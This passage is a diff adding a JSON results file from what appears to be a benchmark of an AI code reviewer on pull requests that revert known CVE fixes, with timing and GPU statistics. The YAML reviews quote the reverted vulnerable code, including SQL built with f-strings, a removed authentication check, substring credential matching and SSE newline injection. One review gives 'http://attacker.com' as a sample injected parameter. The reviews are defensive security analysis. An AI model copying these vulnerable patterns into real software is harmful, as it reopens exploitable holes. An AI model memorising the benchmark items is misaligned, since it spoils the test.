+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        geopandas/io/sql.py\n      issue_header: |\n        SQL Injection\n      issue_content: |\n        The parameterized query using `bindparams` was replaced with f-string interpolation of `schema_name`, `name`, and `geom_name` directly into the SQL string. If any of these values contain a single quote or other SQL metacharacters (e.g., a table name like `my'table`), the query is broken at best, and at worst an attacker who controls the table name or schema can inject arbitrary SQL. The original code correctly used bound parameters to prevent this.\n      start_line: 434\n      end_line: 434\n      existing_code: |\n                    text(f\"SELECT Find_SRID('{schema_name}', '{name}', '{geom_name}');\")\n      improved_code: |\n                    text(\n                        \"SELECT Find_SRID(:schema_name, :name, :geom_name);\"\n                    ).bindparams(\n                        schema_name=schema_name, name=name, geom_name=geom_name\n                    )\n  security_concerns: |\n    SQL injection: In `geopandas/io/sql.py`, the `Find_SRID` query was changed from a parameterized query (using `bindparams`) to an f-string that interpolates `schema_name`, `name`, and `geom_name` directly into the SQL text. Any of these values containing a single quote (e.g., a table name with an apostrophe) will break the query, and a maliciously crafted value could execute arbitrary SQL against the database.\n```",
+   "reasoning_chars": 4115
+  },
+  "revert-cve-2026-102275-pyjwt-okp-keypair": {
+   "seconds": 79.96,
+   "first_token_seconds": 2.7,
+   "prompt_tokens": 4818,
+   "completion_tokens": 4897,
+   "prefill_tok_s": 1783.1,
+   "decode_tok_s": 63.4,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n      jwt/algorithms.py\n      issue_header: |\n        Security Regression\n      issue_content: |\n        The public key consistency check was removed. Previously, after constructing a private key from `d`, the code verified that the derived public key matched the `x` parameter in the JWK. Now the private key is returned without any validation that it corresponds to the advertised public key. A compromised or misconfigured JWKS endpoint could serve a JWK where `x` and `d` are mismatched, and the code would silently accept it. This removes a defense-in-depth check that would catch key rotation errors or tampering.\n      start_line: 1107\n      end_line: 1109\n      existing_code: |\n                if curve == \"Ed25519\":\n                    return Ed25519PrivateKey.from_private_bytes(d)\n                return Ed448PrivateKey.from_private_bytes(d)\n      improved_code: |\n                if curve == \"Ed25519\":\n                    private_key = Ed25519PrivateKey.from_private_bytes(d)\n                else:\n                    private_key = Ed448PrivateKey.from_private_bytes(d)\n                if (\n                    private_key.public_key().public_bytes(\n                        encoding=Encoding.Raw, format=PublicFormat.Raw\n                    )\n                    != x\n                ):\n                    raise InvalidKeyError(\"Public key does not match private key\")\n                return private_key\n    - relevant_file: |\n      jwt/jwks_client.py\n      issue_header: |\n        Redundant State Write\n      issue_content: |\n        In `get_signing_key`, `self._last_successful_fetch = time.monotonic()` is set on line 259 after `get_signing_keys(refresh=True)` returns. However, `_fetch_jwk_set` (called internally by that path) already sets `_last_successful_fetch` on line 177. The second assignment is redundant. More importantly, if `get_signing_keys(refresh=True)` raises (e.g., the endpoint returns no signing keys), `_last_successful_fetch` has already been set by `_fetch_jwk_set`, so the cooldown is active even though the refresh did not produce usable keys. This delays the next retry by up to `cooldown_duration` seconds.\n      start_line: 258\n      end_line: 259\n      existing_code: |\n                    signing_keys = self.get_signing_keys(refresh=True)\n                    self._last_successful_fetch = time.monotonic()\n      improved_code: |\n                    signing_keys = self.get_signing_keys(refresh=True)\n  security_concerns: |\n    Removed key-pair integrity check: In `jwt/algorithms.py`, the validation that the public key derived from the private key (`d`) matches the `x` parameter in the JWK was removed. An attacker who can influence the JWKS content (e.g., via a compromised endpoint or a MITM on a non-HTTPS endpoint) could serve a JWK where `x` and `d` are inconsistent. The old code would have raised `InvalidKeyError`; the new code silently accepts the mismatched pair, potentially leading to use of an unexpected private key.\n```",
+   "reasoning_chars": 17115
+  },
+  "revert-cve-2026-106488-backstage-oidc-email": {
+   "seconds": 80.75,
+   "first_token_seconds": 2.3,
+   "prompt_tokens": 4171,
+   "completion_tokens": 5005,
+   "prefill_tok_s": 1812.1,
+   "decode_tok_s": 63.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: \"No\"\n  key_issues_to_review:\n    - relevant_file: |\n        plugins/auth-backend-module-oidc-provider/src/authenticator.ts\n      issue_header: |\n        Security Concern\n      issue_content: |\n        The `email_verified` check was removed. Previously, the email was only included in the user profile when `email_verified === true`. Now the email is always included regardless of verification status. If the system uses the email for user identification or matching, an unverified (potentially incorrect or spoofed) email could be used to link or create a user identity, which is a security risk.\n      start_line: 64\n      end_line: 64\n      existing_code: |\n        email: input.fullProfile.userinfo.email,\n      improved_code: |\n        ...(input.fullProfile.userinfo.email_verified === true && {\n          email: input.fullProfile.userinfo.email,\n        }),\n    - relevant_file: |\n        packages/backend-defaults/src/entrypoints/urlReader/lib/GitlabUrlReader.ts\n      issue_header: |\n        Potential Bug\n      issue_content: |\n        `validateAndStripGitLabRelativePath` assumes `relativePath` starts with `/` (it builds the prefix as `${relativePath}/`). The old code in `readTree` explicitly handled the case where `relativePath` might not have a leading slash via `trimStart(relativePath, '/')`. If `getGitLabIntegrationRelativePath` can return a value without a leading slash (e.g. `gitlab` instead of `/gitlab`), the `startsWith` check will fail and the method will throw for valid URLs. The same assumption is made in `core.ts` (`extractProjectPath`).\n      start_line: 358\n      end_line: 374\n      existing_code: |\n  private validateAndStripGitLabRelativePath(pathname: string): string {\n    const relativePath = getGitLabIntegrationRelativePath(\n      this.integration.config,\n    );\n    if (!relativePath) {\n      return pathname.replace(/^\\//, '');\n    }\n\n    const relativePathPrefix = `${relativePath}/`;\n    if (!pathname.startsWith(relativePathPrefix)) {\n      throw new Error(\n        `Failed to read GitLab URL from ${pathname}. Url path must start with ${relativePathPrefix}.`,\n      );\n    }\n\n    return pathname.slice(relativePathPrefix.length);\n  }\n      improved_code: |\n  private validateAndStripGitLabRelativePath(pathname: string): string {\n    const relativePath = getGitLabIntegrationRelativePath(\n      this.integration.config,\n    );\n    if (!relativePath) {\n      return pathname.replace(/^\\//, '');\n    }\n\n    const normalizedRelativePath = relativePath.replace(/^\\//, '');\n    const relativePathPrefix = `/${normalizedRelativePath}/`;\n    if (!pathname.startsWith(relativePathPrefix)) {\n      throw new Error(\n        `Failed to read GitLab URL from ${pathname}. Url path must start with ${relativePathPrefix}.`,\n      );\n    }\n\n    return pathname.slice(relativePathPrefix.length);\n  }\n  security_concerns: |\n    Sensitive information exposure: The OIDC authenticator previously guarded against including unverified emails in the user profile (`email_verified === true` check). This guard has been removed, meaning an unverified email from the IdP is now always propagated into the Backstage user profile. If email is used as a user identifier or for access control decisions, an unverified or incorrect email could lead to identity confusion or unauthorized access.\n```",
+   "reasoning_chars": 16556
+  },
+  "revert-cve-2026-114616-authlib-empty-hmac-key": {
+   "seconds": 46.9,
+   "first_token_seconds": 2.81,
+   "prompt_tokens": 4855,
+   "completion_tokens": 2742,
+   "prefill_tok_s": 1727.1,
+   "decode_tok_s": 62.2,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        authlib/jose/rfc7518/oct_key.py\n      issue_header: |\n        Security Regression\n      issue_content: |\n        Removing the empty-key check from `_check_key` allows an empty `bytes` key (`b\"\"`) to be imported as a valid `OctKey`. For HMAC operations, an empty key is trivially guessable and makes any resulting signature forgeable. The removed guard was the only protection against this at import time. If the intent is to defer length validation to the algorithm layer, that layer should still reject zero-length key material; as-is, the check is simply gone.\n      start_line: 67\n      end_line: 70\n      existing_code: |\n      def _check_key(raw_key):\n          # PEM parsers accept leading text, including comments and whitespace.\n          if any(marker in raw_key for marker in POSSIBLE_UNSAFE_KEYS):\n              raise ValueError(\"This key may not be safe to import\")\n      improved_code: |\n      def _check_key(raw_key):\n          if not raw_key:\n              raise ValueError(\"oct key material must not be empty\")\n          # PEM parsers accept leading text, including comments and whitespace.\n          if any(marker in raw_key for marker in POSSIBLE_UNSAFE_KEYS):\n              raise ValueError(\"This key may not be safe to import\")\n  security_concerns: |\n    Empty key material accepted: The removal of the `if not raw_key` guard in `OctKey._check_key` (authlib/jose/rfc7518/oct_key.py) allows an empty bytes key to be imported. When such a key is used for HMAC (e.g. HS256), the resulting MAC is trivially forgeable because the key is known (empty). This is a direct security regression from the previous code that explicitly rejected empty key material.\n```",
+   "reasoning_chars": 9950
+  },
+  "revert-cve-2026-23744-mcpjam-bind-all": {
+   "seconds": 25.61,
+   "first_token_seconds": 2.13,
+   "prompt_tokens": 4040,
+   "completion_tokens": 1475,
+   "prefill_tok_s": 1893.0,
+   "decode_tok_s": 62.8,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        client/src/stores/traffic-log-store.ts\n      issue_header: |\n        Subscriber count corruption\n      issue_content: |\n        When the SSE connection errors out, `sseSubscriberCount` is reset to 0, but the previously-registered cleanup functions (returned by `subscribeToRpcStream`) still exist in mounted components. When those components eventually unmount, their cleanup will decrement the count (potentially into negative territory) and, if the count hits 0 while a *new* connection exists, it will close that new connection prematurely. Example: two components mount (count=2), SSE errors (count=0), a third component mounts (count=1, new connection), then the first component unmounts → count=0 → new connection is closed even though the third component still needs it.\n      start_line: 125\n      end_line: 129\n      existing_code: |\n    sseConnection.onerror = () => {\n      sseConnection?.close();\n      sseConnection = null;\n      sseSubscriberCount = 0; // Reset - old subscribers are effectively orphaned\n    };\n      improved_code: |\n    sseConnection.onerror = () => {\n      sseConnection?.close();\n      sseConnection = null;\n      // Invalidate all existing subscribers so their cleanup is a no-op\n      sseSubscriberCount = 0;\n      activeSubscribers.clear();\n    };\n  security_concerns: |\n    Network exposure: The server hostname is changed from `127.0.0.1` to `0.0.0.0`, binding the Hono server to all network interfaces. While this is standard for Docker containerized deployments (where the container network provides isolation), if this server is ever run outside a container or the container is misconfigured with host networking, the MCP RPC endpoints become reachable from any interface on the host. Ensure the deployment environment enforces network-level access controls.\n```",
+   "reasoning_chars": 4097
+  },
+  "revert-cve-2026-25878-frosh-adminer-no-auth": {
+   "seconds": 29.22,
+   "first_token_seconds": 1.34,
+   "prompt_tokens": 3070,
+   "completion_tokens": 1797,
+   "prefill_tok_s": 2290.7,
+   "decode_tok_s": 64.5,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/Controller/AdminerController.php\n      issue_header: |\n        Authentication Bypass\n      issue_content: |\n        The session-based authentication check (`$_SESSION['frosh_adminer_authenticated']`) has been removed from the `index()` method, and the route is defined with `auth_required => false`. This means the Adminer database management interface is now accessible to any unauthenticated user. Previously, a user had to go through the `login()` endpoint first to set the session flag before `index()` would serve Adminer. Now, anyone who knows the URL can directly access the database management tool without any credential verification.\n      start_line: 52\n      end_line: 57\n    - relevant_file: |\n        src/Controller/AdminerController.php\n      issue_header: |\n        Typo\n      issue_content: |\n        There is a double semicolon (`;;`) at the end of the `chdir` statement. While not a functional bug in PHP, it indicates a copy-paste or editing error and should be cleaned up.\n      start_line: 54\n      end_line: 54\n      existing_code: |\n        chdir(__DIR__ . '/../Adminer');;\n      improved_code: |\n        chdir(__DIR__ . '/../Adminer');\n    - relevant_file: |\n        src/Adminer/index.php\n      issue_header: |\n        Partial SSL Config\n      issue_content: |\n        `adminer_ssl_configuration()` returns the array if *any* of the three values is non-empty. If, for example, only `DATABASE_SSL_CA` is set while `DATABASE_SSL_CERT` and `DATABASE_SSL_KEY` are empty, the returned array will contain `null` values for the missing keys. Passing a partially-populated SSL array to the MySQL connection may cause a connection failure or, depending on the PHP/MySQL driver version, fall back to an unencrypted connection silently. Consider requiring all three values to be present before returning the array.\n      start_line: 23\n      end_line: 29\n      existing_code: |\n        $ssl = [\n            'ca' => EnvironmentHelper::getVariable('DATABASE_SSL_CA'),\n            'cert' => EnvironmentHelper::getVariable('DATABASE_SSL_CERT'),\n            'key' => EnvironmentHelper::getVariable('DATABASE_SSL_KEY'),\n        ];\n\n        return 0 < count(array_filter($ssl)) ? $ssl : null;\n      improved_code: |\n        $ssl = [\n            'ca' => EnvironmentHelper::getVariable('DATABASE_SSL_CA'),\n            'cert' => EnvironmentHelper::getVariable('DATABASE_SSL_CERT'),\n            'key' => EnvironmentHelper::getVariable('DATABASE_SSL_KEY'),\n        ];\n\n        return 0 === count(array_filter($ssl, fn($v) => empty($v))) ? $ssl : null;\n  security_concerns: |\n    Authentication bypass: The `index()` route (which serves the Adminer database management UI) previously required a session flag (`frosh_adminer_authenticated`) set by the `login()` endpoint. This check has been removed, and the route retains `auth_required => false`. As a result, any unauthenticated user who can reach the URL can access the Adminer interface and potentially connect to the production database. This is a critical vulnerability that exposes the database to unauthorized access.\n```",
+   "reasoning_chars": 4622
+  },
+  "revert-cve-2026-33943-happy-dom-export-names": {
+   "seconds": 26.67,
+   "first_token_seconds": 1.43,
+   "prompt_tokens": 3197,
+   "completion_tokens": 1583,
+   "prefill_tok_s": 2228.0,
+   "decode_tok_s": 62.7,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        packages/happy-dom/src/module/ECMAScriptModuleCompiler.ts\n      issue_header: |\n        Removed name validation\n      issue_content: |\n        Removing `VALID_VARIABLE_NAME_REGEXP.test(importName)` means that if an export statement contains a non-identifier token (e.g. `export { \"some-string\" as foo }` or a malformed expression), the generated code will contain an invalid JavaScript identifier (e.g. `$happy_dom.exports['foo'] = some-string`), causing a syntax error at runtime. Previously the regex guard silently skipped such entries. Consider whether a lighter guard (e.g. checking for hyphens or spaces) is still needed, or confirm that upstream parsing guarantees `importName` is always a valid identifier.\n      start_line: 380\n      end_line: 382\n      existing_code: |\n\t\t\t\t\tif (exportName && importName) {\n\t\t\t\t\t\texportCode.push(`$happy_dom.exports['${exportName}'] = ${importName}`);\n\t\t\t\t\t}\n      improved_code: |\n\t\t\t\t\tif (exportName && importName && /^[a-zA-Z_$][a-zA-Z0-9_$]*$/.test(importName)) {\n\t\t\t\t\t\texportCode.push(`$happy_dom.exports['${exportName}'] = ${importName}`);\n\t\t\t\t\t}\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 5472
+  },
+  "revert-cve-2026-35515-nestjs-sse-newline": {
+   "seconds": 21.55,
+   "first_token_seconds": 1.44,
+   "prompt_tokens": 3081,
+   "completion_tokens": 1266,
+   "prefill_tok_s": 2145.3,
+   "decode_tok_s": 62.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        packages/core/router/sse-stream.ts\n      issue_header: |\n        SSE Field Injection\n      issue_content: |\n        The `sanitize` function that stripped `\\r` and `\\n` from `message.type`, `message.id`, and `message.retry` has been removed. If any of these fields contain newline characters, an attacker can inject arbitrary SSE fields. For example, a `message.type` of `\"error\\nid: forged\"` would produce two fields (`event: error` and `id: forged`), and a `message.id` of `\"123\\ndata: secret\"` would inject a fake `data` field. This breaks the SSE protocol and can lead to information disclosure or client-side injection if the client processes the injected fields.\n      start_line: 100\n      end_line: 102\n      existing_code: |\n    let data = message.type ? `event: ${message.type}\\n` : '';\n    data += message.id ? `id: ${message.id}\\n` : '';\n    data += message.retry ? `retry: ${message.retry}\\n` : '';\n      improved_code: |\n    const sanitize = (val: string | number) =>\n      String(val).replace(/[\\r\\n]/g, '');\n    let data = message.type ? `event: ${sanitize(message.type)}\\n` : '';\n    data += message.id ? `id: ${sanitize(message.id)}\\n` : '';\n    data += message.retry ? `retry: ${sanitize(message.retry)}\\n` : '';\n  security_concerns: |\n    SSE field injection: The removal of the `sanitize` function in `sse-stream.ts` allows newline characters in `message.type`, `message.id`, or `message.retry` to inject arbitrary SSE fields into the stream. An attacker who can control these fields (e.g., via a crafted upstream message) can forge `data:` fields to exfiltrate or inject content, or corrupt the event stream structure. This is a protocol-level injection vulnerability.\n```",
+   "reasoning_chars": 3078
+  },
+  "revert-cve-2026-48489-symfony-failure-forward": {
+   "seconds": 102.92,
+   "first_token_seconds": 1.51,
+   "prompt_tokens": 3237,
+   "completion_tokens": 6070,
+   "prefill_tok_s": 2137.4,
+   "decode_tok_s": 59.9,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/Symfony/Component/Security/Http/Authentication/DefaultAuthenticationFailureHandler.php\n      issue_header: |\n        Security: Open Forward Target\n      issue_content: |\n        The `failure_path_parameter` query parameter handling was moved before the `failure_forward` check, so it now also controls the forward (sub-request) target. Previously, in forward mode the path was always the configured `failure_path` or `login_path`—no user input was involved. Now an attacker triggering an auth failure can pass e.g. `?failure_path_parameter=/admin/internal` or `?failure_path_parameter=http://attacker.com` to influence where the sub-request is forwarded. The `http` prefix is accepted, which is unusual for a server-side sub-request and could enable host-header manipulation within the sub-request context. Consider restricting the parameter to relative paths only when `failure_forward` is true, or reverting to the previous behavior where the parameter was ignored in forward mode.\n      start_line: 74\n      end_line: 80\n      existing_code: |\n        $failureUrl = ParameterBagUtils::getRequestParameterValue($request, $options['failure_path_parameter']);\n\n        if (\\is_string($failureUrl) && (str_starts_with($failureUrl, '/') || str_starts_with($failureUrl, 'http'))) {\n            $options['failure_path'] = $failureUrl;\n        } elseif ($this->logger && $failureUrl) {\n            $this->logger->debug(sprintf('Ignoring query parameter \"%s\": not a valid URL.', $options['failure_path_parameter']));\n        }\n      improved_code: |\n        $failureUrl = ParameterBagUtils::getRequestParameterValue($request, $options['failure_path_parameter']);\n\n        if (\\is_string($failureUrl) && (str_starts_with($failureUrl, '/') || (!$options['failure_forward'] && str_starts_with($failureUrl, 'http')))) {\n            $options['failure_path'] = $failureUrl;\n        } elseif ($this->logger && $failureUrl) {\n            $this->logger->debug(sprintf('Ignoring query parameter \"%s\": not a valid URL.', $options['failure_path_parameter']));\n        }\n  security_concerns: |\n    Open forward target via query parameter: The `failure_path_parameter` is now applied before the `failure_forward` branch, meaning a user-supplied query parameter can control the sub-request (forward) destination. The validation accepts `http`-prefixed absolute URLs, which is atypical for a server-side sub-request and could be leveraged for host-header manipulation or to target internal routes that are not meant to be reachable through the authentication-failure flow. In the previous code, the parameter was only consulted in the redirect path, where the browser (and the user) sees the destination URL change.\n```",
+   "reasoning_chars": 20970
+  },
+  "revert-cve-2026-59891-sigstore-oci-credentials": {
+   "seconds": 42.08,
+   "first_token_seconds": 5.16,
+   "prompt_tokens": 6642,
+   "completion_tokens": 2143,
+   "prefill_tok_s": 1286.3,
+   "decode_tok_s": 58.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        packages/oci/src/credentials.ts\n      issue_header: |\n        Credential Leak\n      issue_content: |\n        The replacement of exact canonicalized matching with `key.includes(registry)` introduces a substring-match vulnerability. If the target registry is `docker.io` and the Docker config contains a key like `mydocker.io`, the `find` will match `mydocker.io` and return its credentials for `docker.io`. The removed code explicitly documented that \"Exact (rather than substring) matching is required to avoid sending credentials configured for one registry to a different registry whose name happens to be a substring of the configured key.\" This regression can leak registry credentials to an unintended host.\n      start_line: 49\n      end_line: 53\n      existing_code: |\n  const credKey =\n    Object.keys(dockerConfig.auths || {}).find((key) =>\n      key.includes(registry)\n    ) || registry;\n  const creds = dockerConfig.auths?.[credKey];\n      improved_code: |\n  const credKey =\n    Object.keys(dockerConfig.auths || {}).find((key) =>\n      key === registry\n    ) || registry;\n  const creds = dockerConfig.auths?.[credKey];\n  security_concerns: |\n    Credential misrouting: In `packages/oci/src/credentials.ts`, the new `key.includes(registry)` substring match can select credentials belonging to a different registry. For example, if the image targets registry `docker.io` but the Docker config has an auth entry for `mydocker.io`, the substring match succeeds and the wrong credentials are sent. This is a direct regression from the removed `canonicalizeRegistry` logic, which performed exact host comparison after normalization. An attacker who controls a registry hostname that is a superstring of a legitimate one could receive the victim's credentials.\n```",
+   "reasoning_chars": 6666
+  },
+  "revert-cve-2026-84364-hono-parsebody-nesting": {
+   "seconds": 41.28,
+   "first_token_seconds": 2.15,
+   "prompt_tokens": 3909,
+   "completion_tokens": 2321,
+   "prefill_tok_s": 1819.4,
+   "decode_tok_s": 59.3,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/helper/accepts/accepts.ts\n      issue_header: |\n        Wildcard never matches\n      issue_content: |\n        `matchType` explicitly returns `false` when `acceptType` is `*/*` or `*`. In HTTP content negotiation, `*/*` means \"accept any type\", so it should match the first (or most appropriate) supported type. As written, a client sending `Accept: */*` will never match any entry in `supports` and will always fall through to `defaultSupport`, even when the server supports relevant types. The `getSpecificity` function assigns `*/*` the lowest priority (1), suggesting it is intended as a fallback, but the fallback never actually triggers a match.\n      start_line: 25\n      end_line: 27\n      existing_code: |\n  if (acceptType === '*/*' || acceptType === '*') {\n    return false\n  }\n      improved_code: |\n  if (acceptType === '*/*' || acceptType === '*') {\n    return true\n  }\n    - relevant_file: |\n        src/utils/body.ts\n      issue_header: |\n        DoS via unbounded nesting\n      issue_content: |\n        The removal of `MAX_NESTING_DEPTH` (32) and `MAX_NESTED_OBJECTS` (10 000) eliminates the only guard against resource exhaustion from crafted form data. An attacker can submit a form field with an extremely long dot-notation key (e.g. `a.b.c.d.…` with tens of thousands of segments) or a large number of nested keys, causing the server to allocate an unbounded number of nested objects. Since this is a server-side body parser, this is a realistic denial-of-service vector.\n      start_line: 231\n      end_line: 231\n      existing_code: |\n  const keys = key.split('.')\n      improved_code: |\n  const keys = key.split('.', 33)\n  if (keys.length > 32) {\n    return\n  }\n  security_concerns: |\n    Resource exhaustion (DoS): The PR removes the `MAX_NESTING_DEPTH` and `MAX_NESTED_OBJECTS` limits from `handleParsingNestedValues` in `src/utils/body.ts`. Without these caps, a malicious client can send form data with extremely deep dot-notation keys or a very large number of nested keys, causing unbounded object allocation on the server. This is a denial-of-service vector for any endpoint that parses form bodies with the `dot` option enabled.\n```",
+   "reasoning_chars": 6821
+  },
+  "revert-cve-2026-92692-sulu-smartcontent-sql2": {
+   "seconds": 33.18,
+   "first_token_seconds": 1.82,
+   "prompt_tokens": 3576,
+   "completion_tokens": 1849,
+   "prefill_tok_s": 1966.1,
+   "decode_tok_s": 59.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: |\n    No\n  key_issues_to_review:\n    - relevant_file: |\n        src/Sulu/Component/Content/SmartContent/QueryBuilder.php\n      issue_header: |\n        SQL Injection Risk\n      issue_content: |\n        The `(int)` casts were removed from three query-string interpolations (`$targetGroupId`, `$tag`, `$category`). These values are concatenated directly into SQL2 query strings. If any of these values can be influenced by user input (e.g., via a deserialized request parameter, a crafted API payload, or a future code change that passes a non-integer), the lack of type enforcement opens a query-injection vector. Even if current call sites pass integers, the cast served as a defense-in-depth safeguard. Consider either restoring the cast or validating that the values are strictly numeric before interpolation.\n      start_line: 295\n      end_line: 295\n      existing_code: |\n        return 'page.[' . $property->getName() . '] = ' . $targetGroupId;\n      improved_code: |\n        return 'page.[' . $property->getName() . '] = ' . (int) $targetGroupId;\n    - relevant_file: |\n        src/Sulu/Component/Content/SmartContent/QueryBuilder.php\n      issue_header: |\n        SQL Injection Risk\n      issue_content: |\n        Same issue as above: the `(int)` cast on `$tag` was removed, so a non-numeric value would be interpolated verbatim into the SQL2 where-clause.\n      start_line: 336\n      end_line: 336\n      existing_code: |\n                $sql2Where[] = 'page.[' . $property->getName() . '] = ' . $tag;\n      improved_code: |\n                $sql2Where[] = 'page.[' . $property->getName() . '] = ' . (int) $tag;\n    - relevant_file: |\n        src/Sulu/Component/Content/SmartContent/QueryBuilder.php\n      issue_header: |\n        SQL Injection Risk\n      issue_content: |\n        Same issue as above: the `(int)` cast on `$category` was removed, so a non-numeric value would be interpolated verbatim into the SQL2 where-clause.\n      start_line: 382\n      end_line: 382\n      existing_code: |\n                $sql2Where[] = 'page.[' . $property->getName() . '] = ' . $category;\n      improved_code: |\n                $sql2Where[] = 'page.[' . $property->getName() . '] = ' . (int) $category;\n  security_concerns: |\n    SQL injection via removed type casts: In `QueryBuilder.php`, three `(int)` casts were removed from values interpolated into SQL2 query strings (`$targetGroupId`, `$tag`, `$category`). Previously, the cast guaranteed only a numeric literal reached the query. Now, if any of these variables ever hold a non-integer value (due to a bug, a crafted input, or a future refactor), arbitrary content is injected into the query. This is a defense-in-depth regression that should be addressed before merging.\n```",
+   "reasoning_chars": 4781
+  },
+  "revert-cve-2026-96620-agent-sdk-resume-flag": {
+   "seconds": 33.42,
+   "first_token_seconds": 1.96,
+   "prompt_tokens": 3750,
+   "completion_tokens": 1890,
+   "prefill_tok_s": 1916.9,
+   "decode_tok_s": 60.1,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 2\n  relevant_tests: \"No\"\n  key_issues_to_review:\n    - relevant_file: |\n        src/claude_agent_sdk/_internal/transport/subprocess_cli.py\n      issue_header: |\n        Flag parsing regression\n      issue_content: |\n        The old code used the `--resume={value}` / `--session-id={value}` equals form specifically because the CLI declares `--resume` with an optional value, causing the two-token form to misparse a dash-leading value as a flag rather than a bound argument. The removed comment documents exactly this. Switching to `cmd.extend([\"--resume\", self._options.resume])` reintroduces that bug: if the resume or session-id value starts with `-` (e.g. a token like `-abc123`), the CLI will interpret it as a flag and the command will fail or behave unexpectedly.\n      start_line: 353\n      end_line: 356\n      existing_code: |\n          if self._options.resume:\n            cmd.extend([\"--resume\", self._options.resume])\n\n          if self._options.session_id:\n            cmd.extend([\"--session-id\", self._options.session_id])\n      improved_code: |\n          if self._options.resume:\n            cmd.append(f\"--resume={self._options.resume}\")\n\n          if self._options.session_id:\n            cmd.append(f\"--session-id={self._options.session_id}\")\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 6355
+  }
+ },
+ "machine_before": {
+  "loadavg": [
+   "3.92",
+   "3.75",
+   "4.48"
+  ],
+  "mem_available_gb": 40.3,
+  "swap_used_gb": 18.5
+ },
+ "first_request_seconds": 0.55,
+ "speed": {
+  "seconds": 27.36,
+  "first_token_seconds": 18.59,
+  "prompt_tokens": 21036,
+  "completion_tokens": 512,
+  "prefill_tok_s": 1131.3,
+  "decode_tok_s": 58.4,
+  "finish": "length",
+  "reasoning_chars": 929
+ },
+ "gpu_reviews": {
+  "seconds": 1386.3,
+  "peak_vram_mib": 23726.0,
+  "avg_power_w": 144.7,
+  "max_power_w": 147.416,
+  "energy_j": 198938,
+  "avg_gpu_util": 98.5,
+  "max_temp_c": 68.0,
+  "power_capped_s": 962.5
+ },
+ "two_parallel": {
+  "wall_seconds": 55.6,
+  "tok_s_total": 59.7
+ },
+ "gpu_run": {
+  "seconds": 1472.8,
+  "peak_vram_mib": 23726.0,
+  "avg_power_w": 144.4,
+  "max_power_w": 147.416,
+  "energy_j": 210796,
+  "avg_gpu_util": 98.2,
+  "max_temp_c": 68.0,
+  "power_capped_s": 1007.9
+ },
+ "machine_after": {
+  "loadavg": [
+   "8.32",
+   "7.55",
+   "5.79"
+  ],
+  "mem_available_gb": 30.6,
+  "swap_used_gb": 17.6
+ },
+ "median_review_seconds": 32.125,
+ "filtered": {
+  "cases_in_the_run": 36,
+  "cases_published": 31,
+  "note": "timing totals and medians are of the whole run"
+ }
+}
